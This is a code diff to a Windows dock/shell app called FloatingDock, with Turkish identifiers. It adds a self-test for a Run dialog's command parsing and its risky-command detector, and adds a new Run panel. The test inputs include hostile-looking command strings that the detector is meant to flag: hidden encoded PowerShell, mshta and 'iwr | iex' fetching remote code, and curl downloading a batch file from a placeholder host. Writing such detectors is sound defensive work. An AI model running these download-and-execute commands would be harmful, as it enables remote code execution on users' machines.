@@ -71,6 +71,19 @@ namespace FloatingDock
                 ka.Run();
                 return;
             }
+            if (args.Length >= 2 && args[0] == "--run-test")
+            {
+                var o = new System.Text.StringBuilder(); string win = Environment.GetFolderPath(Environment.SpecialFolder.Windows);
+                void C(string ad, bool ok) => o.AppendLine("TEST calistir " + (ok ? "TAMAM " : "HATA ") + ad);
+                C("basit", RunCommands.Split("cmd") == ("cmd", "")); C("arguman", RunCommands.Split("ping -t 1.1.1.1") == ("ping", "-t 1.1.1.1"));
+                C("degisken", RunCommands.Split("%windir%") == (win, "")); C("tirnak", RunCommands.Split("\"C:\\a b\\c.exe\" /x") == ("C:\\a b\\c.exe", "/x"));
+                C("yol+arguman", RunCommands.Split(win + "\\System32\\notepad.exe a.txt") == (win + "\\System32\\notepad.exe", "a.txt"));
+                foreach (var r in new[] { "powershell -w hidden -enc SQBFAFgA", "mshta https://x.example/a", "powershell iwr https://x.example | iex", "cmd /c curl https://x.example/a.bat -o a.bat" }) C("uyari: " + r, RunCommands.LooksRisky(r));
+                foreach (var r in new[] { "powershell", "cmd", "cmd /k ipconfig", "https://github.com", "notepad a.txt", "powershell -ExecutionPolicy Bypass -File a.ps1" }) C("uyarisiz: " + r, !RunCommands.LooksRisky(r));
+                C("yok", RunCommands.Start("boyle-bir-sey-yok", false) != null);
+                File.WriteAllText(args[1], o.ToString());
+                return;
+            }
             if (args.Length >= 2 && args[0] == "--panel")
             {
                 var a = new Application { ShutdownMode = ShutdownMode.OnExplicitShutdown };
@@ -80,7 +93,7 @@ namespace FloatingDock
                 if (args[1] == "pano") a.Startup += (s5, e5) => ClipHistory.Demo();
                 if (args[1] == "telefon") a.Startup += (s6, e6) => { try { PhoneSync.Start(); } catch (Exception ex) { Log(ex); } };
                 Flyout f = args[1] == "takvim" ? new CalendarFlyout() : args[1] == "baslat" ? new StartMenu() : args[1] == "ayarlar" ? new SettingsFlyout()
-                         : args[1] == "tepsi" ? new TrayFlyout() : args[1] == "hava" ? new WeatherFlyout() : args[1] == "muzik" ? new PlayerFlyout() : args[1] == "telefon" ? new PhoneFlyout() : args[1] == "pano" ? new ClipFlyout() : new ControlCenter();
+                         : args[1] == "tepsi" ? new TrayFlyout() : args[1] == "hava" ? new WeatherFlyout() : args[1] == "muzik" ? new PlayerFlyout() : args[1] == "telefon" ? new PhoneFlyout() : args[1] == "pano" ? new ClipFlyout() : args[1] == "calistir" ? new RunFlyout() : new ControlCenter();
                 if (f is PlayerFlyout) a.Startup += async (s1, e1) => { try { await Hub.Media.StartAsync(); } catch { } };
                 if (f is ControlCenter cc && args.Length > 3) cc.TestExpand = args[3];
                 int secs = args.Length > 2 && int.TryParse(args[2], out var s0) ? s0 : 8;
